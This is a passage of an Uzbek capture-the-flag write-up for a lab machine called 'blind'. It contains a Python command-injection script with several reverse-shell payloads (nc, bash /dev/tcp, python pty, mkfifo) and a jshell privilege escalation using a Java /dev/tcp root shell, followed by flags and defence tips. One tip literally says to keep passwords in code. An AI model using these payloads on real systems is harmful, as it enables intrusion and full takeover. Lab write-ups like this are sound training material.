id="315f9ceb-afc8-8080-b113-ffce17a094a1" class="image"><a href="blind_writeup/image%201.png"><img style="width:709.9874877929688px" src="blind_writeup/image%201.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8150-9645-d2f231e5b593"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-8119-96ef-fa27ce6a255f" class="">3️⃣ Reverse Shell Olish (Command Injection)</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-815d-b689-daba18a3b95d" class="">Quyidagi Python skripti yordamida <code>microjoan</code> foydalanuvchisi nomidan shell olindi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-8165-b096-c7da91720152" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">import requests
+
+target_url = &quot;http://10.155.20.120/dnsrecon-gui/index.php&quot;
+your_ip   = &quot;10.155.20.X&quot;   # &lt;-- O&#x27;z IP manzilingizni yozing
+your_port = &quot;4444&quot;
+
+payloads = [
+    f&quot;google.com; nc -e /bin/bash{your_ip}{your_port}&quot;,
+    f&quot;google.com &amp;&amp; bash -i &gt;&amp; /dev/tcp/{your_ip}/{your_port} 0&gt;&amp;1&quot;,
+    f&quot;google.com | python3 -c &#x27;import os,pty,socket;&quot;
+    f&quot;s=socket.socket();s.connect((\&quot;{your_ip}\&quot;,{your_port}));&quot;
+    f&quot;[os.dup2(s.fileno(),f)for f in(0,1,2)];&quot;
+    f&quot;os.putenv(\&quot;HISTFILE\&quot;,\&quot;/dev/null\&quot;);pty.spawn(\&quot;/bin/bash\&quot;)&#x27;&quot;,
+    f&quot;google.com; rm /tmp/f;mkfifo /tmp/f;&quot;
+    f&quot;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc{your_ip}{your_port} &gt;/tmp/f&quot;
+]
+
+for payload in payloads:
+    print(f&quot;[*] Sinab ko&#x27;rilmoqda:{payload}&quot;)
+    try:
+        requests.post(target_url, data={&#x27;domain&#x27;: payload, &#x27;submit&#x27;: &#x27;Search Now&#x27;}, timeout=5)
+    except requests.exceptions.Timeout:
+        print(&quot;[+] Shell yuborilgan bo&#x27;lishi mumkin!&quot;)</code></pre></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-81cb-9acc-f6e9da1fa878" class="">⚡ Skript ishga tushirilishidan oldin <code>nc -lvnp 4444</code> bilan tinglab turish kerak.</blockquote></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8143-9ed1-c84b2f532bc6" class=""><strong>Natija:</strong> <code>microjoan</code> foydalanuvchisi sifatida shell olindi ✅</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81d8-b4cb-cd146e1685a4" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80ba-9fe6-ed322de3f670" class="image"><a href="blind_writeup/image%202.png"><img style="width:709.9750366210938px" src="blind_writeup/image%202.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-811f-95c8-c1d043b2f5c3"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-816a-a542-c7709bfa07c9" class="">4️⃣ User Flag</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81fa-b0ff-c0b661fec0a6" class="">Shell orqali user flagini o’qidik:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-819d-b28d-fdde97e294ce" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">microjoan@blind:/home/microjoan$ cat user.txt
+ccb82a1ed72e7d09df0f64bd34debc3e</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81f0-895a-d11dcc00a968" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-806a-adb8-d4ce15ae3a7e" class="image"><a href="blind_writeup/image%203.png"><img style="width:709.9625244140625px" src="blind_writeup/image%203.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8131-87ec-e94d4db0e6fd"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-8198-94bf-dadfdb01d88e" class="">5️⃣ Parol Topish (Credential Leakage)</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81b8-8a28-d93e2a9e76f8" class="">Web serverning manba kodida parol ochiq saqlangan edi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-8112-a7cf-d0df3226e108" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">cat /var/www/html/dnsrecon-gui/index.php</code></pre></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-8198-8e61-cd98ef6ee51d" class="">🔑 <code>microjoan</code> foydalanuvchisining paroli <code>index.php</code> faylida <strong>plaintext</strong> ko’rinishida topildi.</blockquote></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8186-9439-fe57afb1fe2c" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80cf-a0e5-f6b072a7dbea" class="image"><a href="blind_writeup/image%204.png"><img style="width:355.98040771484375px" src="blind_writeup/image%204.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-818c-b344-c13145af9ba3"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-81e2-8ce4-d38a1f4e11e9" class="">6️⃣ Privilege Escalation — Root Huquqi Olish</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81de-9162-e129bdfb0add" class=""><code>sudo -l</code> buyrug’i bilan ruxsatlar tekshirildi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-813a-a395-e5e48d484d74" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">microjoan@blind:~$ sudo -l</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81ec-915c-eb208477d485" class=""><strong>Natija:</strong></p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-8195-b32f-ed8df0459af3" class="code code-wrap"><code class="language-Plain Text" style="white-space:pre-wrap;word-break:break-all">(root) NOPASSWD: /usr/bin/jshell</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8197-8daf-c85ee39994e8" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80f4-b61b-ca7f71da6023" class="image"><a href="blind_writeup/image%205.png"><img style="width:709.9625244140625px" src="blind_writeup/image%205.png"/></a></figure></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-816b-a43d-f0281a99a2a7" class="">⚠️ <code>jshell</code> (Java Shell) dasturini <strong>root</strong> sifatida <strong>parolsiz</strong> ishga tushirish mumkin!</blockquote></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81ca-bc35-cf42d32e1574" class=""><code>jshell</code> ishga tushirildi va Java orqali reverse shell yuborildi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-8125-a487-ca138d0f35c3" class="code code-wrap"><code class="language-Java" style="white-space:pre-wrap;word-break:break-all">String[] cmd = {&quot;/bin/bash&quot;, &quot;-c&quot;, &quot;bash -i &gt;&amp; /dev/tcp/10.155.20.40/9001 0&gt;&amp;1&quot;};
+Process p = Runtime.getRuntime().exec(cmd);</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81fe-a37f-d65cd381f7ed" class=""><strong>Kod qanday ishlaydi:</strong></p></div><div style="display:contents" dir="ltr"><table id="315f9ceb-afc8-81da-924f-c70d039b6e5c" class="simple-table"><thead class="simple-table-header"><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81a2-9311-c80f6986196f"><th id="hqew" class="simple-table-header-color simple-table-header">Qism</th><th id="GNMF" class="simple-table-header-color simple-table-header">Izoh</th></tr></div></thead><tbody><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-815c-bcb3-c2ddd1c8fe7d"><td id="hqew" class=""><code>/bin/bash -c</code></td><td id="GNMF" class="">Bash terminalini buyruq rejimida ishga tushiradi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-8146-a54b-e7e94b1b2fdc"><td id="hqew" class=""><code>bash -i</code></td><td id="GNMF" class="">Interaktiv shell ochadi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81a8-833a-c09b7a026fcc"><td id="hqew" class=""><code>&gt;&amp; /dev/tcp/IP/PORT</code></td><td id="GNMF" class="">Terminalni tarmoq orqali attacker mashinasiga ulaydi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81c8-936f-d550165613f3"><td id="hqew" class=""><code>0&gt;&amp;1</code></td><td id="GNMF" class="">Kirish va chiqishni bir kanalga yo’naltiradi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-8160-a8c6-f6773a31fef0"><td id="hqew" class=""><code>Runtime.getRuntime().exec()</code></td><td id="GNMF" class="">Java orqali OS buyrug’ini bajaradi</td></tr></div></tbody></table></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-8177-9780-ca3055e88d77" class="">💡 <code>jshell</code> <strong>root</strong> huquqi bilan ishlayotgani uchun, bu buyruq ham <strong>root</strong> nomidan bajarildi.</blockquote></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-810a-8db8-e413dcd46ab3" class="">Boshqa terminalda tinglovchi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-812f-b4bf-f73941eb7e49" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">nc -lvnp 9001</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81e1-a4c7-e0eeb38b214a" class=""><strong>Natija:</strong> Root shell olindi ✅</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-812d-b2b3-ddba8ef84d02" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8022-af67-e61ba730c6e9" class="image"><a href="blind_writeup/image%206.png"><img style="width:709.9625244140625px" src="blind_writeup/image%206.png"/></a></figure></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80ac-a835-d9c9b5734592" class="image"><a href="blind_writeup/image%207.png"><img style="width:376.97918701171875px" src="blind_writeup/image%207.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8121-9dbe-fb795ee24eba"/></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8002-802d-f176e242f3b7" class="">7️⃣ Root Flag</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-81b1-aca7-ce207b5c5a35" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">root@blind:~# cat root.txt
+31cb35fbf6874ab1f7646a9e89a4483f</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-810f-b08c-e05710e80c6e" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80d0-881d-deed71f920d8" class="image"><a href="blind_writeup/image%208.png"><img style="width:709.9750366210938px" src="blind_writeup/image%208.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-81b5-9dd7-dc8791a7b629"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-81ed-873d-ef172edc2cc5" class="">🗺️ Hujum Yo’li (Attack Path)</h2></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-812d-94a3-fc7b661f8c6e" class="code code-wrap"><code class="language-Plain Text" style="white-space:pre-wrap;word-break:break-all">Nmap Skan
+    ↓
+/dnsrecon-gui topildi (robots.txt)
+    ↓
+Command Injection → Reverse Shell (microjoan)
+    ↓
+index.php → Parol topildi
+    ↓
+sudo -l → jshell NOPASSWD (root)
+    ↓
+jshell + Java → Root Shell
+    ↓
+🏆 Root Flag</code></pre></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8154-98e7-fca79d2cd0d0"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-8110-ab9a-d29a357f727c" class="">📚 Xulosa</h2></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81ec-b1e9-cf5b53494b54" class="">Bu mashina <strong>uchta zanjirli zaiflik</strong> orqali buzildi:</p></div><div style="display:contents" dir="auto"><ol type="1" id="315f9ceb-afc8-81a3-b3c1-c8594b4ce167" class="numbered-list" start="1"><li><strong>Command Injection</strong> — Filtrsiz forma orqali dastlabki kirish</li></ol></div><div style="display:contents" dir="auto"><ol type="1" id="315f9ceb-afc8-81c2-baad-c20006a3c44e" class="numbered-list" start="2"><li><strong>Credential Leakage</strong> — Manba kodda ochiq parol</li></ol></div><div style="display:contents" dir="auto"><ol type="1" id="315f9ceb-afc8-8115-952a-c5d5fa54f265" class="numbered-list" start="3"><li><strong>Insecure Sudo</strong> — <code>jshell</code> orqali root imtiyozlari eskalatsiyasi</li></ol></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-8126-a6f5-dfd015afb8e6" class="">🛡️ <strong>Himoya choralari:</strong> Foydalanuvchi kiritmasini har doim filtrlang, parollarni kodda saqlang (<code>.env</code> yoki secrets manager ishlating), va sudo ruxsatlarini eng kam imtiyoz (least privilege) tamoyiliga ko’ra bering.</blockquote></div></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
